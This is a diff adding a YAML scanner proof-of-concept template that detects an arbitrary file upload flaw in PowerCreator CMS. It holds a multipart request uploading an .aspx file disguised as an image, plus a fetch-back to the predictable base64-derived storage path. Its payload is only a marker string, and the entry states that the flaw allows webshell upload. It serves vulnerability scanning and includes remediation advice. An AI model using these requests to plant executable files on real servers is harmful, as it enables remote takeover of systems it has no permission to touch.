@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3183
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /upload/UploadResourcePic.ashx?ResourceID=8382
+    Headers: 'Content-Type: multipart/form-data; boundary=TssBoundary7361'
+    PostData: "--TssBoundary7361\r\nContent-Disposition: form-data; name=\"file1\"; filename=\"tssvrfy1.aspx\"\r\nContent-Type: image/jpeg\r\n\r\ntsstest123\r\n--TssBoundary7361--\r\n"
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /ResourcePic/ODM4Mg==.ASPX
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: tsstest123
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - file-upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: PowerCreator CMS UploadResourcePic存在任意文件上传漏洞
+    Description: |-
+      北京翰博尔信息技术股份有限公司（简称PowerCreator）成立于2003年，是面向全球音视频领域提供软件开发及产品制造的国际化企业。PowerCreator CMS存在任意文件上传漏洞。攻击者可利用该漏洞上传webshell，获得服务器权限。
+      按预期响应特征判定：响应包含特征串「tsstest123」即判定。 依据：原文：POST /upload/UploadResourcePic.ashx?ResourceID=8382 上传 poc.aspx 后文件位于 /ResourcePic/ODM4Mg==.ASPX；保存名=base64(ResourceID)（base64('8382')=ODM4Mg==）+大写扩展名，回读路径确定；证据为回读正文回显标记 tsstest123。
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 对上传文件做扩展名与内容白名单校验；存储目录与执行权限隔离；升级官方修复版本。
+    AffectedProducts: app:"PowerCreator-CMS" - 特征
+  en:
+    Name: PowerCreator Arbitrary File Upload (Fetch-back Verify)
+    Description: |-
+      Judged by expected response signature: "tsstest123".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Whitelist-validate uploaded file extensions and content; isolate storage from execution; upgrade to the official fixed version.
+    AffectedProducts: PowerCreator
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/zalmgusb3asvlfar
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
